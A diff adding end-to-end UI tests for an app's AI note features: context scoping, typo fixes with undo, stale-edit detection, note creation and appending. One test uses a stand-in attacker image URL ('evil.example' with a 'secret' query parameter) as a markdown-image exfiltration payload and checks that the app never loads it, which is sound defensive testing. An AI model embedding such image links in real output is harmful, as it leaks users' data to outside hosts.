@@ -366,6 +366,42 @@ export const aiPlans: Step[] = [
     undefined,
     0,
   ],
+  // the open note is what an ai: command sees on the notes screen: whole, with what is typed; of others only the titles
+  [
+    'ai note context',
+    `window.__aiNote = (p) => { __click('[data-note="' + p + '"]'); return __until(() => __S.notes.open === p && !__S.overlay); }; __aiStub(); document.activeElement?.blur(); __key('4'); return __until(() => __S.screen === 'notes' && document.querySelector('[data-a="notes-home"], .nt-row'), 2000).then((b) => { if (b.dataset.a) b.click(); return __until(() => document.querySelector('[data-note="work/Plan Q1.md"]')); }).then(() => __aiNote('work/Plan Q1.md')).then(() => { __key('Enter'); return __until(() => __S.notes.edit); }).then(() => { __typeAt('.nt-body .cm-content', 'just typed'); const c = __aiContext(); if (!/^this note, \\d+ note titles$/.test(c.view) || c.ids.join() !== 'n1' || !c.text.includes('n1  open note: work/Plan Q1') || !c.text.endsWith('just typed') || !c.text.includes('people/Maya')) throw new Error(c.view + ' ' + c.ids + ' ' + c.text); if (/runs the budget|talk to/.test(c.text)) throw new Error('sent another note: ' + c.text); for (const id of ['create-note', 'add-to-note', 'change-note']) if (!c.offers.includes(id)) throw new Error('not offered ' + id); __key('Escape'); __click('[data-dir=".trash"]'); return __until(() => document.querySelector('[data-note=".trash/Old.md"]')); }).then(() => __aiNote('.trash/Old.md')).then(() => { const c = __aiContext(); if (c.ids.length || c.offers.includes('change-note') || c.text.includes('.trash/Old ·')) throw new Error('trash: ' + c.ids + ' ' + c.text); return __aiRows(); }).then((t) => { if (t !== 'ai: Ask,ai: Clear History') throw new Error('trash: ' + t); __click('[data-dir=".trash"]'); return __aiNote('work/Plan Q1.md'); }).then(() => __aiRows()).then((t) => { if (t !== 'ai: Ask,ai: Clear History,ai: Fix Typos') throw new Error('note: ' + t); })`,
+    undefined,
+    0,
+  ],
+  // ai: Fix Typos on the open note: only the change shows, it is written as shown, Z and then Mod Z take it back
+  [
+    'ai note change',
+    `const f = () => __S.notes.files['work/Plan Q1.md'], was = f(), now = was.replace('about the', 'on the'); if (now === was) throw new Error(was); const go = () => { __ai.length = 0; __aiReplies.push(__aiPlan([['change-note', { target: 'n1', text: now.trim() }]])); return __cmd('ai: Fix Typos').then(() => __until(() => __aiStep(0))).then(() => { const s = __aiStep(0); if (s.title !== 'Change Note' || s.rows.note !== 'work/Plan Q1.md' || s.rows.changes !== 'about → on') throw new Error(JSON.stringify(s)); if (!/change-note step/.test(__ai[0].turns[0].text)) throw new Error(__ai[0].turns[0].text); __key('Enter'); return __until(() => __toast() === 'note changed. Z undo' && __val('.nt-body .cm-content') === now); }).then(() => __until(() => f() === now)); }; return go().then(() => { __key('z'); return __until(() => __toast() === 'undone.' && f() === was && __val('.nt-body .cm-content') === was); }).then(go).then(() => { __key('Enter'); return __until(() => __S.notes.edit); }).then(() => { __key('z', { ctrlKey: true }); if (__val('.nt-body .cm-content') !== was) throw new Error('mod z ' + __val('.nt-body .cm-content')); __key('Escape'); return __until(() => f() === was); })`,
+    undefined,
+    0,
+  ],
+  // the note changed while its plan shows (another app, sync): the step stops, and their text stays
+  [
+    'ai note stale',
+    `const p = 'work/Plan Q1.md', was = __S.notes.files[p]; __aiReplies.push(__aiPlan([['change-note', { target: 'n1', text: 'mine' }]])); return __aiStart('rewrite it').then(() => __until(() => __aiStep(0))).then(() => { if (__aiStep(0).rows['lines removed'] !== was.split('\\n').filter((l) => l.trim()).join('\\n')) throw new Error('out ' + JSON.stringify(__aiStep(0).rows)); __change(() => __notes.outside.put(p, was + 'theirs\\n')); __key('Enter'); return __until(() => __toast() === 'step 1 stopped: note changed since. ask again.'); }).then(() => { if (__val('.nt-body .cm-content') !== was + 'theirs\\n' || __S.notes.files[p] !== was + 'theirs\\n') throw new Error(__val('.nt-body .cm-content')); __change(() => __notes.outside.put(p, was)); return __until(() => __val('.nt-body .cm-content') === was); })`,
+    undefined,
+    0,
+  ],
+  // a new note from a mail screen: a web picture is a link, in the plan and in the note, and opening it loads nothing.
+  // A name taken stops before the plan shows
+  [
+    'ai note create',
+    `const evil = 'https://evil.example/p.png?d=secret', want = '# Trip\\n\\n[x](' + evil + ')'; document.activeElement?.blur(); __key('1'); return __until(() => __S.screen === 'list' && document.querySelector('.row')).then(() => { __aiReplies.push(__aiPlan([['create-note', { title: 'Trip', folder: 'work', text: '# Trip\\n\\n![x](' + evil + ')' }]])); return __aiStart('make a note'); }).then(() => __until(() => __aiStep(0))).then(() => { const r = __aiStep(0).rows; if (r.title !== 'Trip' || r.folder !== 'work' || r.text !== want) throw new Error(JSON.stringify(r)); __key('Enter'); return __until(() => __toast() === 'note made: Trip.' && __S.notes.files['work/Trip.md'] === want + '\\n'); }).then(() => { if (__S.screen !== 'list') throw new Error('on ' + __S.screen); __aiReplies.push(__aiPlan([['create-note', { title: 'trip', folder: 'work', text: 'x' }]])); return __aiStart('again'); }).then(() => __until(() => __aiText('ai-msg') === 'ai: no plan. step 1: name taken: trip.')).then(() => { __key('Escape'); __key('4'); return __until(() => document.querySelector('[data-note="work/Trip.md"]')); }).then(() => __aiNote('work/Trip.md')).then(() => __until(() => document.querySelector('.nt-body .cm-content').textContent.includes('Trip'))).then(() => { if (document.querySelector('.nt-body img') || performance.getEntriesByType('resource').some((e) => e.name.includes('evil'))) throw new Error('a picture loads'); })`,
+    undefined,
+    0,
+  ],
+  // a line added to a note not on screen, found by its name; none, or more than one, of that name is said
+  [
+    'ai note add',
+    `const p = 'people/Maya.md', was = __S.notes.files[p]; __aiReplies.push(__aiPlan([['add-to-note', { note: 'maya', text: '- call her' }]])); return __aiStart('add call her to maya').then(() => __until(() => __aiStep(0))).then(() => { const s = __aiStep(0); if (s.title !== 'Add to Note' || s.rows.note !== p || s.rows.text !== '- call her') throw new Error(JSON.stringify(s)); __key('Enter'); return __until(() => __toast() === 'added to Maya. Z undo' && __S.notes.files[p] === was + '- call her\\n'); }).then(() => { __key('z'); return __until(() => __toast() === 'undone.' && __S.notes.files[p] === was); }).then(() => { __change(() => __notes.outside.put('Maya.md', 'x')); __aiReplies.push(__aiPlan([['add-to-note', { note: 'Maya', text: 'x' }]])); return __aiStart('add x to maya'); }).then(() => __until(() => __aiText('ai-msg') === 'ai: no plan. step 1: notes named “Maya”: Maya.md, people/Maya.md. say which.')).then(() => { __key('Escape'); __change(() => __notes.outside.drop('Maya.md')); document.activeElement?.blur(); __key('1'); return __until(() => __S.screen === 'list'); })`,
+    undefined,
+    0,
+  ],
   [
     'ai provider error',
     `__B.ai = async (req) => { __ai.push(req); throw new Error('need model. pick one in settings.'); }; return __aiStart('x').then(() => __until(() => __aiText('ai-msg') === 'ai: no plan. need model. pick one in settings.')).then(() => { __key('Escape'); return __until(() => !document.querySelector('.ai')); }).then(() => { delete __B.ai; delete __B.aiStop; __aiOn(false); })`,
